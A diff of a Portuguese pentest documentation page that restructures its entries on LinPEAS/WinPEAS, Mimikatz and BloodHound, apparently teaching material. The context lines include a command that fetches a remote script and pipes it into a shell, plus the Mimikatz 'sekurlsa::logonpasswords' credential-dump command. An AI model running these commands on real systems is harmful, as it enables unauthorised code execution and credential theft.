@@ -16,7 +16,14 @@ Uma vez estabelecido o acesso inicial, geralmente restrito a um usuário de baix
 
 <span class="tool-tag">vulnerabilidades</span> <span class="tool-tag">windows</span> <span class="tool-tag">terminal</span>
 
-* **Descrição Acadêmica/Técnica:** A PEAS Suite (*Privilege Escalation Awesome Scripts*) compreende dois *scripts* de enumeração massiva e automatizada — LinPEAS (Bash, para sistemas Unix-like) e WinPEAS (C#/.NET, para sistemas Windows) — projetados para varrer sistematicamente o sistema operacional comprometido em busca de vetores de escalonamento de privilégios. Em baixo nível, os *scripts* não exploram vulnerabilidades diretamente; em vez disso, executam centenas de verificações determinísticas e heurísticas (leitura de permissões de arquivos SUID/SGID, análise de tarefas *cron*/*Scheduled Tasks*, enumeração de capacidades do *kernel*, busca por credenciais em arquivos de configuração e histórico de *shell*, verificação de *binários* com permissões de execução elevadas) e correlacionam os achados com bancos de dados conhecidos de técnicas de escalonamento (como o GTFOBins), destacando os resultados via codificação de cores baseada em probabilidade de exploração (vermelho para altíssima probabilidade).
+**Para que serve:** Listar configurações inseguras que permitem elevar privilégios em Linux e Windows.
+
+??? info "Como funciona"
+
+    A PEAS Suite (*Privilege Escalation Awesome Scripts*) compreende dois *scripts* de enumeração massiva e automatizada — LinPEAS (Bash, para sistemas Unix-like) e WinPEAS (C#/.NET, para sistemas Windows) — projetados para varrer sistematicamente o sistema operacional comprometido em busca de vetores de escalonamento de privilégios.
+
+    Em baixo nível, os *scripts* não exploram vulnerabilidades diretamente; em vez disso, executam centenas de verificações determinísticas e heurísticas (leitura de permissões de arquivos SUID/SGID, análise de tarefas *cron*/*Scheduled Tasks*, enumeração de capacidades do *kernel*, busca por credenciais em arquivos de configuração e histórico de *shell*, verificação de *binários* com permissões de execução elevadas) e correlacionam os achados com bancos de dados conhecidos de técnicas de escalonamento (como o GTFOBins), destacando os resultados via codificação de cores baseada em probabilidade de exploração (vermelho para altíssima probabilidade).
+
 * **Principais Funcionalidades:**
   * Enumeração exaustiva de permissões de sistema de arquivos, capacidades (*capabilities*) e binários SUID/SGID explorávéis (Linux).
   * Varredura de credenciais em texto claro em arquivos de configuração, históricos de *shell*, variáveis de ambiente e memória de processos.
@@ -55,7 +62,14 @@ curl -s http://10.0.5.100:8080/linpeas.sh | sh > resultado_linpeas.txt
 
 <span class="tool-tag">windows</span> <span class="tool-tag">senhas</span> <span class="tool-tag">active-directory</span> <span class="tool-tag">terminal</span>
 
-* **Descrição Acadêmica/Técnica:** O Mimikatz, desenvolvido em C por Benjamin Delpy, é uma ferramenta de extração de credenciais que opera através da manipulação direta da memória de processos do sistema Windows, especificamente do processo *Local Security Authority Subsystem Service* (LSASS). Em baixo nível, a ferramenta requer privilégios administrativos para abrir um *handle* de acesso ao processo LSASS (via chamadas à API do Windows como OpenProcess e ReadProcessMemory) e realiza a leitura e descriptografia estrutural das regiões de memória onde o sistema operacional armazena, em cache, as credenciais de sessões ativas — incluindo hashes NTLM, tíquetes Kerberos (TGT/TGS) e, em condições específicas (WDigest habilitado), senhas reversivelmente cifradas. Sua funcionalidade mais crítica, o *Pass-the-Hash* e o *Pass-the-Ticket*, permite reutilizar essas credenciais extraídas para autenticação lateral sem jamais conhecer a senha em texto claro do usuário.
+**Para que serve:** Demonstrar como credenciais ficam expostas na memória de sistemas Windows.
+
+??? info "Como funciona"
+
+    O Mimikatz, desenvolvido em C por Benjamin Delpy, é uma ferramenta de extração de credenciais que opera através da manipulação direta da memória de processos do sistema Windows, especificamente do processo *Local Security Authority Subsystem Service* (LSASS).
+
+    Em baixo nível, a ferramenta requer privilégios administrativos para abrir um *handle* de acesso ao processo LSASS (via chamadas à API do Windows como OpenProcess e ReadProcessMemory) e realiza a leitura e descriptografia estrutural das regiões de memória onde o sistema operacional armazena, em cache, as credenciais de sessões ativas — incluindo hashes NTLM, tíquetes Kerberos (TGT/TGS) e, em condições específicas (WDigest habilitado), senhas reversivelmente cifradas. Sua funcionalidade mais crítica, o *Pass-the-Hash* e o *Pass-the-Ticket*, permite reutilizar essas credenciais extraídas para autenticação lateral sem jamais conhecer a senha em texto claro do usuário.
+
 * **Principais Funcionalidades:**
   * Extração de credenciais em texto claro e hashes NTLM diretamente da memória do processo LSASS (*sekurlsa::logonpasswords*).
   * Extração e manipulação de tíquetes Kerberos para ataques *Pass-the-Ticket* e forja de tíquetes (*Golden Ticket*/*Silver Ticket*).
@@ -98,6 +112,8 @@ sekurlsa::logonpasswords
 
 <span class="tool-tag">active-directory</span> <span class="tool-tag">windows</span> <span class="tool-tag">interface-gráfica</span>
 
+**Para que serve:** Visualizar em grafos permissões e relações de risco no *Active Directory*.
+
 !!! info "Instalação avulsa: não vem por padrão no Kali"
 
     1. Atualize a lista de pacotes e instale:
@@ -131,7 +147,14 @@ sekurlsa::logonpasswords
 
     Fontes: [kali.org/tools/bloodhound](https://www.kali.org/tools/bloodhound/) e [README do pacote no Kali](https://gitlab.com/kalilinux/packages/bloodhound/-/blob/kali/master/debian/README.Debian).
 
-* **Descrição Acadêmica/Técnica:** O BloodHound é uma ferramenta de análise de grafos para ambientes *Active Directory* e Azure AD, composta por um coletor de dados (*Ingestor*, tradicionalmente o SharpHound) e uma interface de visualização baseada no banco de dados orientado a grafos Neo4j. Em baixo nível, o coletor enumera exaustivamente o domínio através de consultas LDAP e chamadas de API do Windows (ex: enumeração de sessões via NetSessionEnum, permissões de ACLs via consultas ao *Security Descriptor* de objetos), mapeando relações de confiança complexas — como pertencimento a grupos, permissões delegadas, sessões de logon ativas e privilégios de acesso remoto — que são normalmente invisíveis a uma análise manual. A plataforma então aplica a teoria dos grafos para calcular algoritmicamente o *caminho de menor resistência* (*shortest path*) entre um usuário de baixo privilégio comprometido e o objetivo final (tipicamente, o grupo *Domain Admins*), revelando cadeias de ataque não intencionais decorrentes do acúmulo orgânico de permissões ao longo do tempo.
+??? info "Como funciona"
+
+    O BloodHound é uma ferramenta de análise de grafos para ambientes *Active Directory* e Azure AD, composta por um coletor de dados (*Ingestor*, tradicionalmente o SharpHound) e uma interface de visualização baseada no banco de dados orientado a grafos Neo4j.
+
+    Em baixo nível, o coletor enumera exaustivamente o domínio através de consultas LDAP e chamadas de API do Windows (ex: enumeração de sessões via NetSessionEnum, permissões de ACLs via consultas ao *Security Descriptor* de objetos), mapeando relações de confiança complexas — como pertencimento a grupos, permissões delegadas, sessões de logon ativas e privilégios de acesso remoto — que são normalmente invisíveis a uma análise manual.
+
+    A plataforma então aplica a teoria dos grafos para calcular algoritmicamente o *caminho de menor resistência* (*shortest path*) entre um usuário de baixo privilégio comprometido e o objetivo final (tipicamente, o grupo *Domain Admins*), revelando cadeias de ataque não intencionais decorrentes do acúmulo orgânico de permissões ao longo do tempo.
+
 * **Principais Funcionalidades:**
   * Coleta automatizada e massiva de dados de sessões, permissões (ACLs), grupos e relações de confiança via SharpHound.
   * Visualização interativa em grafo de toda a estrutura de relacionamentos e privilégios do domínio Active Directory.
